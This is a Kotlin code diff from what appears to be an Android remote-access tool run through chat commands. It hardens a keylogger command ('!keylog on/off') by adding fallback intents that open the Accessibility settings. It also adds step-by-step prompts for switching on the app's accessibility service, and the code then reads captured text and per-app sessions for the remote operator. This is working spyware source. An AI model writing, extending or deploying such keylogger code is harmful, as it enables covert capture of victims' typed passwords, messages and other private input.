@@ -89,9 +89,21 @@ class DeviceController(
         when (payload?.lowercase()) {
             "on" -> {
                 if (!AccessibilityHelper.isRunning) {
-                    val i = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                    startActivitySafely(i)
-                    d.sendMsg(":keyboard: **Enable Keylogger**\nOpen Accessibility → ${ctx.packageName} → toggle on")
+                    try {
+                        val i = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                        startActivitySafely(i)
+                    } catch (_: Exception) {
+                        try {
+                            val i = Intent("android.settings.ACCESSIBILITY_SETTINGS").addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                            startActivitySafely(i)
+                        } catch (_: Exception) {}
+                    }
+                    d.sendMsg(":keyboard: **Enable Keylogger**\n" +
+                            "1. Accessibility settings opened\n" +
+                            "2. Find **${ctx.applicationInfo.loadLabel(ctx.packageManager)}**\n" +
+                            "3. Tap it → Toggle **ON**\n" +
+                            "4. Grant permission when prompted\n\n" +
+                            "Then run `!keylog on` again to verify")
                 } else {
                     val text = AccessibilityHelper.getText()
                     val sessions = AccessibilityHelper.getAppSessions()
@@ -101,8 +113,10 @@ class DeviceController(
             }
             "off" -> {
                 if (AccessibilityHelper.isRunning) {
-                    val i = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                    startActivitySafely(i)
+                    try {
+                        val i = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                        startActivitySafely(i)
+                    } catch (_: Exception) {}
                     d.sendMsg(":keyboard: **Disable Keylogger**\nOpen Accessibility → ${ctx.packageName} → toggle off")
                 } else {
                     d.sendMsg(":keyboard: Keylogger not running")
